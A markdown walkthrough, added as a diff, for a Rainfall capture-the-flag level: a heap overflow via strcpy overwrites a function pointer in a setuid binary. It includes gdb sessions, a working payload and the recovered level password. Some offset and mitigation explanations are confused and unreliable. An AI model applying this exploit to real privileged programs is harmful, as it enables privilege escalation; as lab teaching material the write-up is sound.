@@ -1,0 +1,243 @@
+# Walkthrough Level6
+
+## Introduction
+Level6 is part of the Rainfall challenge series, where the goal is to escalate privileges by exploiting a vulnerable binary. This walk-through covers analyzing the binary, identifying vulnerabilities, and obtaining elevated access.
+
+## Binary Information
+The binary is a 32-bit ELF executable targeting the Intel 80386 architecture. It is dynamically linked and ships with full symbol information intact — no stripping — which makes static analysis considerably more comfortable. The `file` command confirms its properties:
+```bash
+level6@RainFall:~$ file level6
+level6: setuid setgid ELF 32-bit LSB executable, Intel 80386, version 1 (SYSV), dynamically linked (uses shared libs), for GNU/Linux 2.6.24, BuildID[sha1]=0xb1a5ce594393de0f273c64753cede6da01744479, not stripped
+```
+
+## Security Checks
+A `checksec` audit confirms the binary is nearly defenseless against classic exploitation techniques:
+
+```bash
+level6@RainFall:~$ checksec --file level6
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level6
+```
+
+**Key observations:**
+> **No RELRO** : The GOT is freely writable — function pointer tables can be corrupted.
+
+> **No stack canary** : The return address is completely exposed to overflow attacks.
+
+> **NX disabled** : Stack pages carry execute permissions, permitting injected shellcode.
+
+> **No PIE** : The binary always loads at its compiled base address, making every address trivially predictable.
+
+## Source Code Analysis
+The program uses `malloc` to carve out two heap regions: one 64-byte buffer for storing user input, and a 4-byte slot for a function pointer. It then uses `strcpy` — which does zero bounds checking — to copy a command-line argument into the 64-byte buffer. The function pointer is initialised to `m`, but if the overflow reaches it, we can replace it with any address we choose.
+
+Key points:
+* Calls `malloc()` to allocate 64 bytes.
+* Uses `strcpy()` to copy user input without any size validation.
+* The function pointer sits immediately after the buffer in heap memory, making it the natural overflow target.
+* Replacing the function pointer with the address of `n()` causes the program to read and print the password file.
+
+```c
+void main(undefined4 param_1, int param_2) {
+    char *__dest;
+    code **ppcVar1;
+
+    __dest = (char *)malloc(64);
+    ppcVar1 = (code **)malloc(4); // 64 + 4 = 68 (buffer) + 4 (function pointer) = 72 bytes total
+    *ppcVar1 = m;
+    strcpy(__dest, *(char **)(param_2 + 4)); // Vulnerability: buffer overflow
+    (**ppcVar1)(); // Function pointer execution
+    return;
+}
+
+void n(void) {
+    system("/bin/cat /home/user/level7/.pass");
+    return;
+}
+```
+
+## Exploitation Strategy
+
+We need to:
+1. Overflow the 64-byte buffer far enough to reach the adjacent function pointer.
+2. Replace that pointer with the address of `n()`, which unconditionally prints the password.
+
+### Finding the Overflow Offset
+Using a cyclic pattern:
+```bash
+gdb-peda$ pattern create 100
+'AAA%AAsAABAA$AAnAACAA-AA(AADAA;AA)AAEAAaAA0AAFAAbAA1AAGAAcAA2AAHAAdAA3AAIAAeAA4AAJAAfAA5AAKAAgAA6AAL'
+```
+Finding the exact overwrite offset:
+```bash
+gdb-peda$ pattern offset 0x65414149
+1698775369 found at offset: 72
+```
+
+### Finding the Target Function Address
+```bash
+level6@RainFall:~$ objdump -d level6  | grep -w n
+08048454 <n>:
+```
+
+
+### Diving Deep into Heap Memory to Understand What Happens  
+
+I intend to set four breakpoints to observe what happens after `malloc()`, when the address of the `m` function is stored in the second allocation (4), and after the overflow occurs.
+```
+pwndbg> disassemble 
+Dump of assembler code for function main:
+   0x0804847c <+0>:     push   ebp
+   0x0804847d <+1>:     mov    ebp,esp
+=> 0x0804847f <+3>:     and    esp,0xfffffff0
+   0x08048482 <+6>:     sub    esp,0x20
+   0x08048485 <+9>:     mov    DWORD PTR [esp],0x40
+   0x0804848c <+16>:    call   0x8048350 <malloc@plt>
+   0x08048491 <+21>:    mov    DWORD PTR [esp+0x1c],eax
+   0x08048495 <+25>:    mov    DWORD PTR [esp],0x4
+   0x0804849c <+32>:    call   0x8048350 <malloc@plt>
+   0x080484a1 <+37>:    mov    DWORD PTR [esp+0x18],eax
+   0x080484a5 <+41>:    mov    edx,0x8048468
+   0x080484aa <+46>:    mov    eax,DWORD PTR [esp+0x18]
+   0x080484ae <+50>:    mov    DWORD PTR [eax],edx
+   0x080484b0 <+52>:    mov    eax,DWORD PTR [ebp+0xc]
+   0x080484b3 <+55>:    add    eax,0x4
+   0x080484b6 <+58>:    mov    eax,DWORD PTR [eax]
+   0x080484b8 <+60>:    mov    edx,eax
+   0x080484ba <+62>:    mov    eax,DWORD PTR [esp+0x1c]
+   0x080484be <+66>:    mov    DWORD PTR [esp+0x4],edx
+   0x080484c2 <+70>:    mov    DWORD PTR [esp],eax
+   0x080484c5 <+73>:    call   0x8048340 <strcpy@plt>
+   0x080484ca <+78>:    mov    eax,DWORD PTR [esp+0x18]
+   0x080484ce <+82>:    mov    eax,DWORD PTR [eax]
+   0x080484d0 <+84>:    call   eax
+   0x080484d2 <+86>:    leave
+   0x080484d3 <+87>:    ret
+End of assembler dump.
+pwndbg> b *0x08048491
+Breakpoint 2 at 0x8048491
+pwndbg> b *0x080484a1
+Breakpoint 3 at 0x80484a1
+pwndbg> b *0x080484c2
+Breakpoint 4 at 0x80484c2
+pwndbg> b *0x080484ca
+Breakpoint 5 at 0x80484ca
+```
+
+The offset shifts from 72 to 80 on a 64-bit host machine — `malloc` rounds allocations up differently depending on the architecture. We will see this play out in the heap visualisation below.
+
+So, our payload is like:
+python2 -c "print 'A'*80 + '\x54\x84\x04\x08'"
+
+Let's run it and see what happens.
+
+```
+r `python2 -c "print 'A'*80 + '\x54\x84\x04\x08'"`
+Starting program: /home/kali/rainfall/level6/level6 `python2 -c "print 'A'*80 + '\x54\x84\x04\x08'"` 
+pwndbg> c
+Continuing.
+
+Breakpoint 2, 0x08048491 in main ()
+```
+We hit our first breakpoint. Let's inspect the heap with `vis`:
+
+```
+pwndbg> vis 
+0x804a198       0x00000000      0x00000051      ....Q...
+0x804a1a0       0x00000000      0x00000000      ........
+0x804a1a8       0x00000000      0x00000000      ........
+0x804a1b0       0x00000000      0x00000000      ........
+0x804a1b8       0x00000000      0x00000000      ........
+0x804a1c0       0x00000000      0x00000000      ........
+0x804a1c8       0x00000000      0x00000000      ........
+0x804a1d0       0x00000000      0x00000000      ........
+0x804a1d8       0x00000000      0x00000000      ........
+0x804a1e0       0x00000000      0x00000000      ........
+0x804a1e8       0x00000000      0x00021e19      ........         <-- Top chunk
+pwndbg> p 0x51
+$1 = 81
+```
+The chunk size is `0x51` (81 bytes) — confirming that on a 64-bit host, `malloc(64)` actually reserves 80 usable bytes before the function pointer slot. That explains the offset discrepancy. Let's continue to the second breakpoint:
+```
+pwndbg> c                                                                                                                                                                                   
+Continuing.                                                                                                                                                                         
+Breakpoint 3, 0x080484a1 in main ()
+pwndbg> vis
+0x804a198       0x00000000      0x00000051      ....Q...
+0x804a1a0       0x00000000      0x00000000      ........
+0x804a1a8       0x00000000      0x00000000      ........
+0x804a1b0       0x00000000      0x00000000      ........
+0x804a1b8       0x00000000      0x00000000      ........
+0x804a1c0       0x00000000      0x00000000      ........
+0x804a1c8       0x00000000      0x00000000      ........
+0x804a1d0       0x00000000      0x00000000      ........
+0x804a1d8       0x00000000      0x00000000      ........
+0x804a1e0       0x00000000      0x00000000      ........
+0x804a1e8       0x00000000      0x00000011      ........
+0x804a1f0       0x00000000      0x00000000      ........
+0x804a1f8       0x00000000      0x00021e09      ........         <-- Top chunk
+```
+
+The second `malloc(4)` chunk has appeared at `0x804a1e8`. Now let's advance to the third breakpoint to confirm `m`'s address is installed into that slot:
+
+```
+pwndbg> c                                                                                                                                                                                   
+Continuing.                                                                                                                                                                         
+Breakpoint 4, 0x080484c2 in main ()
+pwndbg> vis
+0x804a198       0x00000000      0x00000051      ....Q...
+0x804a1a0       0x00000000      0x00000000      ........
+0x804a1a8       0x00000000      0x00000000      ........
+0x804a1b0       0x00000000      0x00000000      ........
+0x804a1b8       0x00000000      0x00000000      ........
+0x804a1c0       0x00000000      0x00000000      ........
+0x804a1c8       0x00000000      0x00000000      ........
+0x804a1d0       0x00000000      0x00000000      ........
+0x804a1d8       0x00000000      0x00000000      ........
+0x804a1e0       0x00000000      0x00000000      ........
+0x804a1e8       0x00000000      0x00000011      ........
+0x804a1f0       0x08048468      0x00000000      h.......
+0x804a1f8       0x00000000      0x00021e09      ........         <-- Top chunk
+
+```
+
+`0x08048468` — the address of `m` — is now sitting in the function pointer slot at `0x804a1f0`. Let's trigger the overflow and watch it get replaced:
+
+```
+pwndbg> c
+Continuing.
+Breakpoint 5, 0x080484ca in main ()
+pwndbg> vis
+0x804a198       0x00000000      0x00000051      ....Q...
+0x804a1a0       0x41414141      0x41414141      AAAAAAAA 
+0x804a1a8       0x41414141      0x41414141      AAAAAAAA  
+0x804a1b0       0x41414141      0x41414141      AAAAAAAA 
+0x804a1b8       0x41414141      0x41414141      AAAAAAAA 
+0x804a1c0       0x41414141      0x41414141      AAAAAAAA 
+0x804a1c8       0x41414141      0x41414141      AAAAAAAA 
+0x804a1d0       0x41414141      0x41414141      AAAAAAAA 
+0x804a1d8       0x41414141      0x41414141      AAAAAAAA
+0x804a1e0       0x41414141      0x41414141      AAAAAAAA
+0x804a1e8       0x41414141      0x41414141      AAAAAAAA 
+0x804a1f0       0x08048454      0x00000000      T.......  
+0x804a1f8       0x00000000      0x00021e09      ........         <-- Top chunk   
+```
+
+The function pointer slot now holds `0x08048454` — the address of `n` — instead of `m`. When execution resumes, the `call eax` at `+84` will invoke `n`, which reads and prints the password.
+
+## Gaining Access
+Exploit the vulnerability by crafting input to overwrite the function pointer with `n()`'s address:
+```bash
+level6@RainFall:~$ ./level6 `python2 -c "print 'A'*72 + '\x54\x84\x04\x08'"`
+f73dcb7a06f60e3ccc608990b0a046359d42a1a0489ffeefd0d9cb2d7c9cb82d
+```
+
+## Mitigation Strategies
+To harden this binary against such attacks, the following measures should be applied:
+1. **Bounds checking**: Swap `strcpy()` for `strncpy()` to enforce a hard size limit on copies.
+2. **Enable stack canaries**: Place integrity guards around saved return addresses to detect corruption early.
+3. **Use DEP (NX enabled)**: Mark the stack non-executable so injected code cannot run.
+4. **Remove SUID/SGID bits**: Eliminate the privilege vector that makes this exploit worthwhile.
+
+## Conclusion
+Level6 demonstrates how heap-adjacent function pointers become lethal when combined with an unbounded `strcpy`. The absence of any heap or stack hardening means a carefully sized input string can silently redirect the call to an entirely different function, bypassing the intended control flow without triggering a single visible error.
